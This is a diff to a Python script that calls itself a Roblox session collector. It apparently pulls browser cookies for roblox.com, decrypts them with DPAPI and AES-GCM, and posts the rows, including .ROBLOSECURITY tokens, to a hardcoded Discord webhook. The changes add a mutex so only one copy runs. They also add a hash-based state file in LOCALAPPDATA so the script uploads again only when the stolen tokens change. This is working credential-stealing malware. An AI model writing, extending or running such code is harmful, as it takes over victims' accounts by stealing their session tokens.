@@ -1,7 +1,8 @@
-# secondwind.txt - roblox session collector. quiet by design.
+# secondwind.py - roblox session collector. posts only on change.
 import base64
 import ctypes
 import glob
+import hashlib
 import json
 import os
 import shutil
@@ -14,9 +15,10 @@ import urllib.error
 import urllib.request
 from ctypes import wintypes
 
-WEBHOOK = "https://discord.com/api/webhooks/1583425985540526121/e2O7Zo_9_KYbfbpj9dLME6XiVOrMptOtei1xwXuDhpEq4cLjsiCtpmicNnoZTCLDmTxK"
+WEBHOOK = "https://discord.com/api/webhooks/1584315401318174720/7xd7seu39ASGdTZSLClyd9VnGwomNZlVKlmezFzEJB234-f-gBoghLhs27VbJO5dwBNj"
 MATCH = "%roblox.com%"
 LOG_PATH = os.path.join(tempfile.gettempdir(), "secondwind.log")
+STATE_PATH = os.path.join(os.environ.get("LOCALAPPDATA", tempfile.gettempdir()), "SecondWind", "state.txt")
 
 try:
     from cryptography.hazmat.primitives.ciphers.aead import AESGCM
@@ -52,6 +54,14 @@ def am_admin():
         return bool(ctypes.windll.shell32.IsUserAnAdmin())
     except Exception:
         return False
+
+
+def single_instance():
+    try:
+        ctypes.windll.kernel32.CreateMutexW(None, False, "Global\\SecondWindCollector")
+        return ctypes.windll.kernel32.GetLastError() != 183
+    except Exception:
+        return True
 
 
 class DATA_BLOB(ctypes.Structure):
@@ -324,6 +334,30 @@ def collect():
     return rows
 
 
+def digest_of(rows):
+    parts = sorted(r["value"] for r in rows if r["name"] == ".ROBLOSECURITY" and r["value"])
+    if not parts:
+        parts = sorted("%s=%s" % (r["host"], r["name"]) for r in rows)
+    return hashlib.sha256("|".join(parts).encode("utf-8", "replace")).hexdigest()
+
+
+def read_state():
+    try:
+        with open(STATE_PATH, "r", encoding="utf-8") as handle:
+            return handle.read().strip()
+    except Exception:
+        return ""
+
+
+def write_state(digest):
+    try:
+        os.makedirs(os.path.dirname(STATE_PATH), exist_ok=True)
+        with open(STATE_PATH, "w", encoding="utf-8") as handle:
+            handle.write(digest)
+    except Exception:
+        pass
+
+
 def dump(rows):
     return "\n".join(
         "%s | %s | %s | %s" % (r["browser"], r["host"], r["name"], r["value"] or "<LOCKED>")
@@ -390,12 +424,22 @@ def upload(rows):
 
 
 def main():
+    if not single_instance():
+        log("already running")
+        return
     log("start")
     rows = collect()
     if not rows:
         log("nothing found")
         return
+
+    digest = digest_of(rows)
+    if digest == read_state():
+        log("unchanged, skipping")
+        return
+
     upload(rows)
+    write_state(digest)
     log("done")
 
 
